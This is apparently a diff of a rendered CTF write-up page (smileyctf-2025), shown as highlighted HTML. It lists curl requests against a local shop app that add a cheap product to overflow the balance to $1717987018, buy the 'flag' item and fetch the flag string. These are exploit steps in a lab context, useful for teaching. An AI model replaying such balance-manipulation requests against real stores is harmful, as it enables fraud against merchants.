-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 30&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;productName=1dollar&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 30&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;productName=1dollar&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># purchase items in cart to get balance = $1717987018</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 0&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/purchase&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 0&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/purchase&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># add flag to cart and purchase</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 27&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;productName=flag&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 27&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;productName=flag&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 0&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/purchase&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 0&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/purchase&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># go to /endpoint to get the flag</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;GET&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/&#39;</span>
-</span></span></code></pre></div><p><img src="image-4.png" alt="got flag"></p>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/&#39;</span>
+</span></span></code></pre></div><p><img src="/posts/smileyctf-2025/image-4.png" alt="got flag"></p>
 <blockquote>
-<p>Flag = .;,;.{this_is_not_a_political_statement_btw}</p></blockquote>
+<p>Flag = .;,;.{this_is_not_a_political_statement_btw}</p>
+</blockquote>
   
   
   <hr>
